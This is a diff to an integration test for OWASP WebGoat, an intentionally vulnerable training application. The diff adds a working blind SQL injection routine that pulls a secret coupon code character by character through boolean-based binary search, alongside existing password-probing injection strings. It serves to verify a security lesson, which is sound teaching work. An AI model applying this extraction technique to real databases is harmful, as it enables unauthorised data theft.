@@ -4,6 +4,9 @@
  */
 package org.owasp.webgoat.integration;
 
+import static org.assertj.core.api.Assertions.assertThat;
+
+import io.restassured.RestAssured;
 import java.util.HashMap;
 import java.util.Map;
 import org.junit.jupiter.api.Test;
@@ -12,7 +15,8 @@ public class SqlInjectionAdvancedIntegrationTest extends IntegrationTest {
 
   @Test
   public void runTests() {
-    startLesson("SqlInjectionAdvanced");
+    // restart, so a user created before the blind SQL injection tables also gets them
+    startLesson("SqlInjectionAdvanced", true);
 
     Map<String, Object> params = new HashMap<>();
     params.put("username_reg", "tom' AND substring(password,1,1)='t");
@@ -45,6 +49,10 @@ public class SqlInjectionAdvancedIntegrationTest extends IntegrationTest {
     checkAssignment(webGoatUrlConfig.url("SqlInjectionAdvanced/attack6b"), params, true);
 
     params.clear();
+    params.put("coupon_code", readStaffCouponBlind());
+    checkAssignment(webGoatUrlConfig.url("SqlInjectionAdvanced/blind"), params, true);
+
+    params.clear();
     params.put(
         "question_0_solution",
         "3");
@@ -61,5 +69,45 @@ public class SqlInjectionAdvancedIntegrationTest extends IntegrationTest {
     checkAssignment(webGoatUrlConfig.url("SqlInjectionAdvanced/quiz"), params, true);
 
     checkResults("SqlInjectionAdvanced");
+  }
+
+  /** Reads the staff coupon code one true or false answer at a time, by binary search. */
+  private String readStaffCouponBlind() {
+    int length = 0;
+    while (!inStock("4 AND (SELECT LENGTH(code) FROM staff_coupons) = " + length)) {
+      length++;
+      assertThat(length).isLessThanOrEqualTo(20);
+    }
+    var code = new StringBuilder();
+    for (int position = 1; position <= length; position++) {
+      int low = 32;
+      int high = 126;
+      while (low < high) {
+        int middle = (low + high) / 2;
+        if (inStock(
+            "4 AND ASCII(SUBSTRING((SELECT code FROM staff_coupons),%d,1)) > %d"
+                .formatted(position, middle))) {
+          low = middle + 1;
+        } else {
+          high = middle;
+        }
+      }
+      code.append((char) low);
+    }
+    return code.toString();
+  }
+
+  private boolean inStock(String articleId) {
+    return RestAssured.given()
+        .when()
+        .relaxedHTTPSValidation()
+        .cookie("JSESSIONID", getWebGoatCookie())
+        .queryParam("id", articleId)
+        .get(webGoatUrlConfig.url("SqlInjectionAdvanced/blind/article"))
+        .then()
+        .statusCode(200)
+        .extract()
+        .jsonPath()
+        .getBoolean("inStock");
   }
 }
